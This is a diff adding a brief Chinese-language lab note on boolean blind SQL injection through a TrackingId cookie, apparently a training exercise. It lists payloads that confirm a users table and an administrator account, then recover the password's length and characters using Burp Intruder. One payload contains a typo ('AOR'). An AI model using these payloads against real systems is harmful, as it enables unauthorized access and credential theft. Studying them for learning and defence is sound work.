@@ -1,0 +1,19 @@
+# 布尔盲注
+
+# 这题通过 burp 抓包发现有个 Tracking ID，利用这个 Tracking ID 来进行盲注
+    题目给的 payload 类似 Tracking ID=...(抓包原ID)' AND '1'='1 来进行盲注测试
+    其实也可以给个错的ID，并用 OR 连接，如 Tracking ID=' OR '1'='1 ，分清逻辑即可
+    有以下几个点需要盲注：
+    # 确认确有 users 这张表
+      # TrackingId=' OR (SELECT 'a' FROM users LIMIT 1)='a
+    # 确认确有 administrator 这个user
+      # TrackingId=' AOR (SELECT 'a' FROM users WHERE username='administrator')='a
+    # 盲注确认 administrator 的 password 的长度；
+      # TrackingId=' OR (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password)>1)='a
+      # 二分确认长度为 20
+    # 逐位盲注爆破 password
+      # TrackingId=' OR (SELECT SUBSTRING(password,1,1) FROM users WHERE username='administrator')='a
+      # 送入Intruder，爆破末尾的 'a，grep_match里加一条 Welcome back （为真时的返回）
+
+
+# 实际中还需要再爆破表名、列数、列名，同样用information_schema.xxx，AND 还是 OR 要判断清楚
